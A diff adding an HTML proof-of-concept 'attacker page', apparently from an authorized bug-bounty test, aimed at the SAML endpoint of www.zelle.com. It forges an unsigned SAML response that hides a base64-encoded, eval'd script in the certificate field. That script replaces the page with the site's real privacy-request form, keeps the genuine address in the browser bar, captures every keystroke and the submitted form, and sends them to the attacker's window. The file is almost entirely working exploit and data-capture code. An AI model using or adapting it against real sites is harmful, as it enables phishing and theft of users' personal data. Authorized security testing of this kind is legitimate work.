@@ -1,0 +1,42 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><meta name=referrer content=no-referrer><title>Attacker page (authorized test)</title>
+<h1>Attacker page (authorized security test)</h1>
+<p>By xenoids@wearehackerone.com. Use made-up data only. Nothing is stored: what www.zelle.com sends to this page is only shown below.</p>
+<p>Each press of Open makes the site's SAML module save the test result "Failed" in its settings.</p>
+<form method=post action="https://www.zelle.com/samlassertion" target=zelle>
+<input type=hidden name=RelayState value=testValidate>
+<input type=hidden name=SAMLResponse id=saml>
+<button style="font-size:24px">Open</button></form>
+<h2>Received by the attacker</h2>
+<pre id=log style="background:#111;color:#0f0;padding:1em;min-height:12em;white-space:pre-wrap"></pre>
+<script>
+// Runs on https://www.zelle.com
+async function payload() {
+  const form = "/california-b2b-data-privacy-rights-request";
+  const send = (what, value) => opener.postMessage({what, value}, "*");
+  send("script running on", document.domain);
+  const html = await (await fetch(form)).text();   // the site's real form page
+  history.replaceState(null, "", form);            // the address bar now shows that page's address
+  document.open(); document.write(html); document.close();
+  send("page shown to the victim", location.href);
+  document.addEventListener("input", e => send(e.target.name, e.target.value), true);
+  document.addEventListener("submit", e => {       // the form goes to the attacker only
+    e.preventDefault(); e.stopImmediatePropagation();
+    send("submitted form", Object.fromEntries(new FormData(e.target)));
+  }, true);
+}
+const cert = "<svg/onload='eval(atob(`" + btoa("(" + payload + ")()") + "`))'>";
+// The digest does not cover the signature block, so it is the same for every payload.
+const xml = '<samlp:Response xmlns:samlp="urn:oasis:names:tc:SAML:2.0:protocol" Destination="https://www.zelle.com/samlassertion" ID="_q7zk" Version="2.0"><ds:Signature xmlns:ds="http://www.w3.org/2000/09/xmldsig#"><ds:SignedInfo><ds:CanonicalizationMethod Algorithm="http://www.w3.org/2001/10/xml-exc-c14n#"/><ds:SignatureMethod Algorithm="http://www.w3.org/2001/04/xmldsig-more#rsa-sha256"/><ds:Reference URI="#_q7zk"><ds:Transforms><ds:Transform Algorithm="http://www.w3.org/2001/10/xml-exc-c14n#"/></ds:Transforms><ds:DigestMethod Algorithm="http://www.w3.org/2001/04/xmlenc#sha256"/><ds:DigestValue>HV2YbPlecxpPSDecUQ7uoSvCM7aeX1fm+Tsq6aK3jcE=</ds:DigestValue></ds:Reference></ds:SignedInfo><ds:SignatureValue>QQ==</ds:SignatureValue><ds:KeyInfo><ds:X509Data><ds:X509Certificate>'
+  + cert.replace(/</g, "&lt;").replace(/>/g, "&gt;")
+  + '</ds:X509Certificate></ds:X509Data></ds:KeyInfo></ds:Signature><samlp:Status><samlp:StatusCode Value="urn:oasis:names:tc:SAML:2.0:status:Success"></samlp:StatusCode></samlp:Status><saml:Assertion xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion" ID="_q7zka" IssueInstant="2027-01-01T00:00:00Z" Version="2.0"><saml:Issuer>q7zk</saml:Issuer></saml:Assertion></samlp:Response>';
+document.getElementById("saml").value = btoa(xml);
+
+const seen = {};
+addEventListener("message", e => {
+  if (e.origin !== "https://www.zelle.com") return;
+  seen[e.data.what] = e.data.value;
+  document.getElementById("log").textContent = "from " + e.origin + "\n" + Object.entries(seen)
+    .map(([k, v]) => k + ": " + (typeof v === "string" ? v : JSON.stringify(v, null, 1))).join("\n");
+});
+</script>
